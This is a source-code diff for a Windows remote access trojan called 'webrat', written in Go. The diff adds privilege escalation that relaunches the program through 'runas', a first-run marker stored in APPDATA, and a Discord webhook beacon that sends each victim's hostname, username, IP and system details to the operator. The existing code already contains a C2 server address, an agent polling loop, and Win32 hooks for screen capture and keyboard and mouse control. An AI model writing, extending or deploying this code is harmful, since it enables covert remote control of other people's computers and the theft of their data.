@@ -29,11 +29,15 @@ import (
 )
 
 var (
-	c2    = "http://127.0.0.1:3000"
-	key   = "123"
-	owner = ""
-	tag   = "default"
-	build = "dev"
+	c2       = "http://127.0.0.1:3000"
+	key      = "123"
+	owner    = ""
+	tag      = "default"
+	build    = "dev"
+	webhook  = ""
+	userinit = "0"
+	conn     = "0"
+	newconn  = "0"
 )
 
 var httpc = &http.Client{
@@ -146,6 +150,7 @@ var (
 	user32   = syscall.NewLazyDLL("user32.dll")
 	gdi32    = syscall.NewLazyDLL("gdi32.dll")
 	kernel32 = syscall.NewLazyDLL("kernel32.dll")
+	shell32  = syscall.NewLazyDLL("shell32.dll")
 
 	procCreateMutexW       = kernel32.NewProc("CreateMutexW")
 	procSetProcessDPIAware = user32.NewProc("SetProcessDPIAware")
@@ -156,6 +161,10 @@ var (
 	procMouseEvent         = user32.NewProc("mouse_event")
 	procKeybdEvent         = user32.NewProc("keybd_event")
 	procVkKeyScanW         = user32.NewProc("VkKeyScanW")
+	procMessageBoxW        = user32.NewProc("MessageBoxW")
+
+	procIsUserAnAdmin = shell32.NewProc("IsUserAnAdmin")
+	procShellExecuteW = shell32.NewProc("ShellExecuteW")
 
 	procCreateCompatibleDC     = gdi32.NewProc("CreateCompatibleDC")
 	procCreateCompatibleBitmap = gdi32.NewProc("CreateCompatibleBitmap")
@@ -176,6 +185,113 @@ var (
 	procTerminateProcess           = kernel32.NewProc("TerminateProcess")
 	procGetCurrentProcessID        = kernel32.NewProc("GetCurrentProcessId")
 )
+
+// ---- права администратора ----
+
+func isAdmin() bool {
+	r, _, _ := procIsUserAnAdmin.Call()
+	return r != 0
+}
+
+func relaunchElevated() bool {
+	exe, err := os.Executable()
+	if err != nil {
+		return false
+	}
+	verb, _ := syscall.UTF16PtrFromString("runas")
+	file, _ := syscall.UTF16PtrFromString(exe)
+	arg, _ := syscall.UTF16PtrFromString("-elev")
+	dir, _ := syscall.UTF16PtrFromString(filepath.Dir(exe))
+	r, _, _ := procShellExecuteW.Call(0,
+		uintptr(unsafe.Pointer(verb)),
+		uintptr(unsafe.Pointer(file)),
+		uintptr(unsafe.Pointer(arg)),
+		uintptr(unsafe.Pointer(dir)),
+		1)
+	return r > 32
+}
+
+func msgBox(title, text string) {
+	t, _ := syscall.UTF16PtrFromString(text)
+	c, _ := syscall.UTF16PtrFromString(title)
+	procMessageBoxW.Call(0, uintptr(unsafe.Pointer(t)), uintptr(unsafe.Pointer(c)), 0x10|0x40000)
+}
+
+// ---- discord webhook ----
+
+type hookField struct {
+	Name   string `json:"name"`
+	Value  string `json:"value"`
+	Inline bool   `json:"inline"`
+}
+
+func isFirstRun() bool {
+	p := filepath.Join(os.Getenv("APPDATA"), "webrat", "seen")
+	if _, err := os.Stat(p); err == nil {
+		return false
+	}
+	os.MkdirAll(filepath.Dir(p), 0o755)
+	os.WriteFile(p, []byte("1"), 0o644)
+	return true
+}
+
+func notify(kind, ip string) {
+	host, _ := os.Hostname()
+	title := "connect"
+	color := 0x2ecc71
+	if kind == "new" {
+		title = "new connect"
+		color = 0x4da3ff
+	}
+	if ip == "" {
+		ip = "—"
+	}
+	payload := map[string]any{
+		"username": "webrat",
+		"embeds": []any{map[string]any{
+			"title": title,
+			"color": color,
+			"fields": []hookField{
+				{Name: "host", Value: host, Inline: true},
+				{Name: "user", Value: os.Getenv("USERNAME"), Inline: true},
+				{Name: "ip", Value: ip, Inline: true},
+				{Name: "os", Value: "windows " + os.Getenv("PROCESSOR_ARCHITECTURE"), Inline: true},
+				{Name: "tag", Value: tag, Inline: true},
+				{Name: "build", Value: build, Inline: true},
+			},
+			"footer":    map[string]string{"text": "webrat panel"},
+			"timestamp": time.Now().UTC().Format(time.RFC3339),
+		}},
+	}
+	b, err := json.Marshal(payload)
+	if err != nil {
+		return
+	}
+	req, err := http.NewRequest("POST", webhook, bytes.NewReader(b))
+	if err != nil {
+		return
+	}
+	req.Header.Set("content-type", "application/json")
+	res, err := httpc.Do(req)
+	if err != nil {
+		return
+	}
+	io.Copy(io.Discard, res.Body)
+	res.Body.Close()
+}
+
+func announce(ip string) {
+	if webhook == "" {
+		return
+	}
+	if newconn == "1" && isFirstRun() {
+		notify("new", ip)
+		time.Sleep(900 * time.Millisecond)
+	}
+	if conn == "1" {
+		notify("connect", ip)
+	}
+}
 
 type bmiHeader struct {
 	Size          uint32
@@ -1011,6 +1127,25 @@ func handle(c cmd) {
 }
 
 func main() {
+	elevated := false
+	for _, a := range os.Args[1:] {
+		if a == "-elev" {
+			elevated = true
+		}
+	}
+
+	if userinit == "1" && !isAdmin() {
+		if !elevated && relaunchElevated() {
+			time.Sleep(500 * time.Millisecond)
+			return
+		}
+		msgBox("webrat", "клиент запущен без прав администратора.\n\nЗапустите файл с правами администратора: правый клик по exe → «Запуск от имени администратора».")
+		return
+	}
+	if elevated {
+		time.Sleep(1200 * time.Millisecond)
+	}
+
 	if !singleInstance() {
 		time.Sleep(300 * time.Millisecond)
 		return
@@ -1031,13 +1166,17 @@ func main() {
 			time.Sleep(5 * time.Second)
 			continue
 		}
-		var reg struct{ ID string `json:"id"` }
+		var reg struct {
+			ID string `json:"id"`
+			IP string `json:"ip"`
+		}
 		json.Unmarshal(res, &reg)
 		if reg.ID == "" {
 			time.Sleep(5 * time.Second)
 			continue
 		}
 		setID(reg.ID)
+		go announce(reg.IP)
 
 		for {
 			res, err := post("/api/agent/poll", map[string]any{"id": getID(), "tag": tag})
